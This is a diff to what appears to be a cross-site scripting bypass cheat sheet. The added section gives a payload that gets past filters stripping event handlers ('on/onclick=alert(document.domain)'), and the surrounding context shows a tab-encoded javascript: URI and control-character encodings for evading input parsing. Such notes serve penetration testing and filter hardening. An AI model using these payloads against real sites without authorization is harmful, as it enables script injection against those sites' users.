@@ -17,6 +17,14 @@ javascript%09:prompt(document.domain)
 ```
 It is important to remember how HTML parse tabs, carriage returns and line feeds within attributes of an element.
 
+## Bypassing removal of your events
+A lot of applications attempt to strip known events. An application was looking for on<EVENT> but there was a bypass. Check for ways to bypass the checks.
+
+The one that worked in that application was:
+```
+on/onclick=alert(document.domain)
+```
+
 ## Able to inject script, iframe, anchor but something is parsing your input?
 %0A,%1A,%0B,%1B,%0C,%1C,%0D,%1D,%0E,%1E,%0F,%1F may be able to help you
 ```html
